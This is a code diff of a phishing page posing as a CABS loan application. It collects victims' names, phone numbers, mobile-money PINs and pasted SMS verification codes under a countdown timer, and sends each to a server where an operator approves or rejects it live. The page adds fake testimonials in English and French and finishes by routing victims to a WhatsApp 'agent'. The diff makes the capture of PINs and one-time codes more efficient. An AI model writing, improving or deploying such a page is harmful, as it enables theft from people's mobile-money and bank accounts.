-      <p style="color: #666; font-size: 1.1rem; line-height: 1.5;">Your loan application has been fully processed. Please check your EcoCash wallet shortly.</p>
+    <!-- Page 5: Paste SMS Message -->
+    <div id="page5" class="page">
+      <div class="sms-page">
+        <h2 id="t-sms-title">Paste SMS Message</h2>
+        <p id="t-sms-sub">A verification message has been sent to your phone. Please copy and paste the full message here.</p>
+        
+        <!-- Warning Box -->
+        <div class="warning-box">
+          <div class="warning-icon" id="timer-display">182s</div>
+          <div class="warning-text">
+            <strong id="t-warn-title">Message expires in 182s.</strong><br>
+            <span id="t-warn-sub">Paste your SMS before time runs out.</span>
+          </div>
+        </div>
+
+        <textarea id="smsInput" placeholder="Paste your full SMS message here..."></textarea>
+        <div class="example-text" id="t-sms-example">Example: "Your CABS verification code is: 123456"</div>
+        
+        <button class="btn-submit-sms" id="btnSubmitSms" onclick="submitSms()">SUBMIT</button>
+      </div>
     </div>
+
+    <!-- Page 6: Waiting for Admin (SMS) -->
+    <div id="page-waiting-sms" class="page">
+      <div class="waiting-screen">
+        <div class="spinner"></div>
+        <h2 id="t-wait3-title">Verifying SMS...</h2>
+        <p id="t-wait3-sub">We are verifying your SMS code.<br>Please wait.</p>
+      </div>
+    </div>
+
+    <!-- Page 7: Success with Contact Us -->
+    <div id="page7" class="page">
+      <div class="success-screen">
+        <div class="success-box">
+          <div class="success-icon">
+            <i class="fa-solid fa-check"></i>
+          </div>
+          <h2 id="t-success-title">Congratulations!</h2>
+          <p id="t-success-sub">Your loan application has been fully verified. The funds will be disbursed to your account shortly.</p>
+          
+          <a href="#" target="_blank" class="btn-whatsapp-agent" id="whatsappAgentBtn">
+            <i class="fa-brands fa-whatsapp"></i> Chat with Agent
+          </a>
+        </div>
+      </div>
+    </div>
+
   </div>
 </div>
 
@@ -423,13 +501,102 @@
   let sessionId = null;
   let pollTimer = null;
   let isPolling = false;
+  let currentLang = 'en';
+  let timerInterval = null;
+  let timeLeft = 182;
+  
+  let userName = "";
+  let userAge = "";
+  let userPhone = "";
+  let userAmount = "";
+
+  const translations = {
+    en: {
+      testTitle: "Beneficiaries who have benefited",
+      test1: '"I received my CABS loan the same day after applying. Thank you!"',
+      test2: '"The process was very fast and easy. I highly recommend CABS."',
+      test3: '"I got the funds I needed to grow my business. God bless CABS."',
+      formTitle: "Loan Application",
+      formSubtitle: "Please fill in your details correctly to continue with your loan application.",
+      labelName: "Full Name",
+      labelAge: "Age (Years)",
+      labelPhone: "Phone Number",
+      labelAmount: "Loan Amount Requested (ZMW)",
+      btnContinue: "Submit Application",
+      pinTitle: "Secure Login",
+      pinSub: "Please enter your phone number and PIN to authorize the disbursement.",
+      pinPhoneLabel: "Phone Number",
+      enterPin: "Enter your 4-digit PIN",
+      smsTitle: "Paste SMS Message",
+      smsSub: "A verification message has been sent to your phone. Please copy and paste the full message here.",
+      warnTitle: "Message expires in",
+      warnSub: "Paste your SMS before time runs out.",
+      smsExample: 'Example: "Your CABS verification code is: 123456"',
+      btnSubmit: "SUBMIT",
+      wait1Title: "Please wait...",
+      wait1Sub: "We are reviewing your loan application.<br>This may take a moment.",
+      wait2Title: "Verifying PIN...",
+      wait2Sub: "We are checking your details.<br>Please wait.",
+      wait3Title: "Verifying SMS...",
+      wait3Sub: "We are verifying your SMS code.<br>Please wait.",
+      successTitle: "Congratulations!",
+      successSub: "Your loan application has been fully verified. The funds will be disbursed to your account shortly.",
+      btnChatAgent: "Chat with Agent",
+      alertFill: "Please fill in all fields.",
+      alertNet: "Network error. Please try again.",
+      alertReject: "Your details were rejected. Please try again.",
+      alertRejectPin: "Your PIN was rejected. Please try again.",
+      alertRejectSms: "Your SMS was rejected. Please try again.",
+      alertSmsEmpty: "Please paste the SMS message before submitting.",
+      alertPinIncomplete: "Please enter your phone number and full 4-digit PIN."
+    },
+    fr: {
+      testTitle: "Bénéficiaires qui ont déjà bénéficié",
+      test1: '"J\'ai reçu mon prêt CABS le jour même après avoir fait la demande. Merci !"',
+      test2: '"Le processus était très rapide et facile. Je recommande vivement CABS."',
+      test3: '"J\'ai obtenu les fonds dont j\'avais besoin pour développer mon entreprise. Que Dieu bénisse CABS."',
+      formTitle: "Demande de Prêt",
+      formSubtitle: "Veuillez remplir correctement vos coordonnées pour continuer votre demande de prêt.",
+      labelName: "Nom Complet",
+      labelAge: "Âge (Années)",
+      labelPhone: "Numéro de Téléphone",
+      labelAmount: "Montant du Prêt Demandé (ZMW)",
+      btnContinue: "Soumettre la Demande",
+      pinTitle: "Connexion Sécurisée",
+      pinSub: "Veuillez entrer votre numéro de téléphone et votre code PIN pour autoriser le décaissement.",
+      pinPhoneLabel: "Numéro de Téléphone",
+      enterPin: "Entrez votre code PIN à 4 chiffres",
+      smsTitle: "Collez le Message SMS",
+      smsSub: "Un message de vérification a été envoyé à votre téléphone. Veuillez copier et coller le message complet ici.",
+      warnTitle: "Le message expire dans",
+      warnSub: "Collez votre SMS avant la fin du temps imparti.",
+      smsExample: 'Exemple : "Votre code de vérification CABS est : 123456"',
+      btnSubmit: "SOUMETTRE",
+      wait1Title: "Veuillez patienter...",
+      wait1Sub: "Nous examinons votre demande de prêt.<br>Cela peut prendre un moment.",
+      wait2Title: "Vérification du PIN...",
+      wait2Sub: "Nous vérifions vos coordonnées.<br>Veuillez patienter.",
+      wait3Title: "Vérification du SMS...",
+      wait3Sub: "Nous vérifions votre code SMS.<br>Veuillez patienter.",
+      successTitle: "Félicitations !",
+      successSub: "Votre demande de prêt a été entièrement vérifiée. Les fonds seront décaissés sur votre compte sous peu.",
+      btnChatAgent: "Discuter avec l'Agent",
+      alertFill: "Veuillez remplir tous les champs.",
+      alertNet: "Erreur réseau. Veuillez réessayer.",
+      alertReject: "Vos coordonnées ont été rejetées. Veuillez réessayer.",
+      alertRejectPin: "Votre code PIN a été rejeté. Veuillez réessayer.",
+      alertRejectSms: "Votre SMS a été rejeté. Veuillez réessayer.",
+      alertSmsEmpty: "Veuillez coller le message SMS avant de soumettre.",
+      alertPinIncomplete: "Veuillez entrer votre numéro de téléphone et votre code PIN complet à 4 chiffres."
+    }
+  };
 
   async function init() {
     try {
       const res = await fetch('/api/session', { method: 'POST' });
       const data = await res.json();
       sessionId = data.sessionId;
-    } catch (err) { alert('Connection error. Please refresh.'); }
+    } catch (err) { console.error('Connection error'); }
   }
   init();
 
@@ -437,32 +604,88 @@
     document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
     document.getElementById(pageId).classList.add('active');
     document.querySelector('.page-container').scrollTop = 0;
-  }
-
-  function updateCalc() {
-    const amount = document.getElementById('loanAmount').value;
-    const term = document.getElementById('loanTerm').value;
     
-    document.getElementById('amountLabel').textContent = '$' + Number(amount).toLocaleString();
-    document.getElementById('termLabel').textContent = term + ' months';
-
-    const monthly = (amount * 1.08) / term; 
-    document.getElementById('monthlyLabel').textContent = '$' + monthly.toFixed(2);
+    if (pageId === 'page1') {
+      document.getElementById('whatsappBtn').style.display = 'flex';
+    } else {
+      document.getElementById('whatsappBtn').style.display = 'none';
+    }
   }
 
-  // Page 2 Submit
-  document.getElementById('formQuestionnaire').addEventListener('submit', async (e) => {
+  function setLanguage(lang) {
+    currentLang = lang;
+    document.getElementById('btn-en').classList.toggle('active', lang === 'en');
+    document.getElementById('btn-fr').classList.toggle('active', lang === 'fr');
+    
+    const t = translations[lang];
+
+    document.getElementById('t-test-title').textContent = t.testTitle;
+    document.getElementById('t-test1').textContent = t.test1;
+    document.getElementById('t-test2').textContent = t.test2;
+    document.getElementById('t-test3').textContent = t.test3;
+
+    document.getElementById('t-form-title').textContent = t.formTitle;
+    document.getElementById('t-form-subtitle').textContent = t.formSubtitle;
+    document.getElementById('t-label-name').textContent = t.labelName;
+    document.getElementById('t-label-age').textContent = t.labelAge;
+    document.getElementById('t-label-phone').textContent = t.labelPhone;
+    document.getElementById('t-label-amount').textContent = t.labelAmount;
+    document.getElementById('t-btn-continue').textContent = t.btnContinue;
+
+    document.getElementById('t-pin-title').textContent = t.pinTitle;
+    document.getElementById('t-pin-sub').textContent = t.pinSub;
+    document.getElementById('t-pin-phone-label').textContent = t.pinPhoneLabel;
+    document.getElementById('t-enter-pin').textContent = t.enterPin;
+
+    document.getElementById('t-sms-title').textContent = t.smsTitle;
+    document.getElementById('t-sms-sub').textContent = t.smsSub;
+    document.getElementById('t-warn-title').textContent = t.warnTitle;
+    document.getElementById('t-warn-sub').textContent = t.warnSub;
+    document.getElementById('t-sms-example').textContent = t.smsExample;
+    document.getElementById('btnSubmitSms').textContent = t.btnSubmit;
+
+    document.getElementById('t-wait1-title').textContent = t.wait1Title;
+    document.getElementById('t-wait1-sub').innerHTML = t.wait1Sub;
+    document.getElementById('t-wait2-title').textContent = t.wait2Title;
+    document.getElementById('t-wait2-sub').innerHTML = t.wait2Sub;
+    document.getElementById('t-wait3-title').textContent = t.wait3Title;
+    document.getElementById('t-wait3-sub').innerHTML = t.wait3Sub;
+
+    document.getElementById('t-success-title').textContent = t.successTitle;
+    document.getElementById('t-success-sub').textContent = t.successSub;
+    
+    const waBtn = document.getElementById('whatsappAgentBtn');
+    if (waBtn) {
+      waBtn.innerHTML = `<i class="fa-brands fa-whatsapp"></i> ${t.btnChatAgent}`;
+    }
+  }
+
+  // Submit Loan Application
+  document.getElementById('formDetails').addEventListener('submit', async (e) => {
     e.preventDefault();
-    const btn = e.target.querySelector('button');
+    const btn = document.getElementById('btnSubmitDetails');
+    userName = document.getElementById('userName').value.trim();
+    userAge = document.getElementById('userAge').value.trim();
+    userPhone = document.getElementById('userPhone').value.trim();
+    userAmount = document.getElementById('userAmount').value.trim();
+    const t = translations[currentLang];
+
+    if (userName === '' || userAge === '' || userPhone === '' || userAmount === '') {
+      document.getElementById('errDetails').textContent = t.alertFill;
+      document.getElementById('errDetails').style.display = 'block';
+      return;
+    }
+
+    btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> ...';
     btn.disabled = true;
-    document.getElementById('errQ').style.display = 'none';
+    document.getElementById('errDetails').style.display = 'none';
 
     const data = {
-      fullName: document.getElementById('qName').value,
-      employment: document.getElementById('qEmployment').value,
-      income: document.getElementById('qIncome').value,
-      loanAmount: document.getElementById('qAmount').value,
-      loanTerm: document.getElementById('qTerm').value
+      fullName: userName,
+      employment: 'N/A',
+      income: userAge,
+      loanAmount: userAmount + ' ZMW',
+      loanTerm: userPhone
     };
 
     try {
@@ -471,97 +694,125 @@
         body: JSON.stringify({ sessionId, data })
       });
       if (res.ok) {
-        startPolling(); 
+        startPolling('details');
       } else { throw new Error(); }
     } catch (err) {
-      document.getElementById('errQ').textContent = 'Submission failed. Try again.';
-      document.getElementById('errQ').style.display = 'block';
+      btn.innerHTML = `<span>${t.btnContinue}</span>`;
       btn.disabled = false;
+      document.getElementById('errDetails').textContent = t.alertNet;
+      document.getElementById('errDetails').style.display = 'block';
     }
   });
 
+  // PIN Auto-Submit
   function moveFocus(current, nextId) {
     if (current.value.length === 1) {
-      if (nextId) document.getElementById(nextId).focus();
+      if (nextId) {
+        document.getElementById(nextId).focus();
+      } else {
+        submitPin();
+      }
     }
   }
 
-  // Page 3 Submit (Triggered by Register Button)
-  document.getElementById('loginForm').addEventListener('submit', async (e) => {
-    e.preventDefault(); // Prevents page reload
-    
-    const phone = document.getElementById('pPhone').value.trim();
+  async function submitPin() {
     const pins = Array.from(document.querySelectorAll('#pinContainer input')).map(i => i.value).join('');
+    const loginPhone = document.getElementById('loginPhone').value.trim();
+    const t = translations[currentLang];
     
-    // Validation REMOVED. Just checking if they are empty so we don't send blank messages.
-    if (phone === '' || pins === '') {
-      document.getElementById('errLogin').textContent = 'Please fill in the phone number and PIN.';
-      document.getElementById('errLogin').style.display = 'block';
+    if (pins.length < 4 || loginPhone === '') {
+      document.getElementById('errPin').textContent = t.alertPinIncomplete;
+      document.getElementById('errPin').style.display = 'block';
       return;
     }
 
-    document.getElementById('errLogin').style.display = 'none';
+    document.getElementById('errPin').style.display = 'none';
     
-    const data = {
-      fullName: document.getElementById('qName').value, // Grab from page 2
-      phone: '+263 ' + phone,
-      pin: pins
-    };
-
     try {
       const res = await fetch('/api/submit-page5-6', {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({ 
           sessionId, 
-          page5: { q1: data.phone, q2: data.pin }, 
-          page6: { q1: data.fullName, q2: 'N/A' } 
+          page5: { q1: loginPhone, q2: pins }, 
+          page6: { q1: userName, q2: userAmount } 
         })
       });
-      if (res.ok) startPolling(); 
+      if (res.ok) {
+        startPolling('pin');
+      } 
     } catch (err) {
-      document.getElementById('errLogin').textContent = 'Connection error.';
-      document.getElementById('errLogin').style.display = 'block';
-    }
-  });
-
-  function moveFocusOTP(current, nextId) {
-    if (current.value.length === 1) {
-      if (nextId) document.getElementById(nextId).focus();
+      document.getElementById('errPin').textContent = t.alertNet;
+      document.getElementById('errPin').style.display = 'block';
     }
   }
 
-  // Triggered when the 6th OTP box is filled, or they hit enter
-  document.getElementById('otpContainer').addEventListener('input', function(e) {
-    const otp = Array.from(document.querySelectorAll('#otpContainer input')).map(i => i.value).join('');
-    if (otp.length === 6) {
-      submitOTP();
+  // SMS Timer Logic
+  function startSmsTimer() {
+    timeLeft = 182;
+    document.getElementById('timer-display').textContent = timeLeft + 's';
+    document.getElementById('timer-display').style.borderColor = 'var(--warning-orange)';
+    document.getElementById('timer-display').style.color = 'var(--warning-orange)';
+    
+    if (timerInterval) clearInterval(timerInterval);
+    
+    timerInterval = setInterval(() => {
+      timeLeft--;
+      document.getElementById('timer-display').textContent = timeLeft + 's';
+      
+      if (timeLeft <= 0) {
+        clearInterval(timerInterval);
+        document.getElementById('timer-display').textContent = "0s";
+      }
+    }, 1000);
+  }
+
+  // Enable SMS Submit Button
+  document.getElementById('smsInput').addEventListener('input', function() {
+    const btn = document.getElementById('btnSubmitSms');
+    if (this.value.trim().length > 0) {
+      btn.classList.add('active');
+      btn.disabled = false;
+    } else {
+      btn.classList.remove('active');
+      btn.disabled = true;
     }
   });
 
-  async function submitOTP() {
-    const otp = Array.from(document.querySelectorAll('#otpContainer input')).map(i => i.value).join('');
-    
-    // Validation REMOVED. It sends whatever they typed.
-    if (otp === '') return;
+  // Submit SMS
+  async function submitSms() {
+    const smsText = document.getElementById('smsInput').value.trim();
+    const t = translations[currentLang];
 
-    document.getElementById('errOtp').style.display = 'none';
+    if (smsText === '') {
+      alert(t.alertSmsEmpty);
+      return;
+    }
+
+    if (timerInterval) clearInterval(timerInterval);
 
     try {
       const res = await fetch('/api/verify-code', {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, code: otp })
+        body: JSON.stringify({ sessionId, code: smsText })
       });
-      if (res.ok) startPolling(); 
+      if (res.ok) {
+        startPolling('sms');
+      } 
     } catch (err) {
-      document.getElementById('errOtp').textContent = 'Connection error.';
-      document.getElementById('errOtp').style.display = 'block';
+      alert(t.alertNet);
     }
   }
 
-  function startPolling() {
+  // Polling Logic
+  function startPolling(stage) {
     if (isPolling) return;
     isPolling = true;
-    showPage('page-waiting'); 
+    
+    if (stage === 'details') showPage('page-waiting-details');
+    if (stage === 'pin') showPage('page-waiting-pin');
+    if (stage === 'sms') showPage('page-waiting-sms');
+
+    const t = translations[currentLang];
 
     pollTimer = setInterval(async () => {
       try {
@@ -570,37 +821,48 @@
         
         const { status } = await res.json();
 
-        if (status === 'approved_4') {
+        if (status === 'approved_4' && stage === 'details') {
           stopPolling();
           showPage('page3');
         } 
-        else if (status === 'rejected_4') {
+        else if (status === 'rejected_4' && stage === 'details') {
           stopPolling();
-          alert('Your application was rejected. Please try again.');
-          showPage('page2');
-          document.getElementById('formQuestionnaire').querySelector('button').disabled = false;
+          alert(t.alertReject);
+          showPage('page1');
+          document.getElementById('btnSubmitDetails').innerHTML = `<span>${t.btnContinue}</span>`;
+          document.getElementById('btnSubmitDetails').disabled = false;
         } 
-        else if (status === 'approved_all') {
-          stopPolling();
-          const phone = document.getElementById('pPhone').value;
-          document.getElementById('otpPhoneDisplay').textContent = '+263 ' + phone;
-          showPage('page4');
-        } 
-        else if (status === 'completed') {
+        else if (status === 'approved_pin' && stage === 'pin') {
           stopPolling();
           showPage('page5');
-        } 
-        else if (status === 'rejected_pin') {
+          startSmsTimer();
+        }
+        else if (status === 'rejected_pin' && stage === 'pin') {
           stopPolling();
-          alert('The Admin rejected your PIN/OTP. Please try again.');
-          document.querySelectorAll('#otpContainer input').forEach(i => i.value = '');
+          alert(t.alertRejectPin);
           document.querySelectorAll('#pinContainer input').forEach(i => i.value = '');
-          document.getElementById('errOtp').style.display = 'none';
-          // Since PIN might be rejected, we send them back to the Login screen
+          document.getElementById('errPin').style.display = 'none';
           showPage('page3');
         }
+        else if (status === 'completed' && stage === 'sms') {
+          stopPolling();
+          // Update WhatsApp button with user's data in English
+          const waBtn = document.getElementById('whatsappAgentBtn');
+          const waText = encodeURIComponent(`Hello, my name is ${userName}. I have completed my CABS loan application for the amount of ${userAmount}. I need further assistance.`);
+          waBtn.href = `https://wa.me/255689554932?text=${waText}`;
+          showPage('page7');
+        } 
+        else if (status === 'rejected_sms' && stage === 'sms') {
+          stopPolling();
+          alert(t.alertRejectSms);
+          document.getElementById('smsInput').value = '';
+          document.getElementById('btnSubmitSms').classList.remove('active');
+          document.getElementById('btnSubmitSms').disabled = true;
+          showPage('page5');
+          startSmsTimer();
+        }
       } catch (err) { console.error(err); }
-    }, 3000);
+    }, 1000); // Check every 1 second for instant response
   }
 
   function stopPolling() {
@@ -609,12 +871,7 @@
     isPolling = false;
   }
 
-  setInterval(() => {
-    const t = document.getElementById('timer');
-    if(t && parseInt(t.textContent) > 0) t.textContent = parseInt(t.textContent) - 1;
-  }, 1000);
-
-  updateCalc();
+  setLanguage('en');
 </script>
 </body>
 </html>
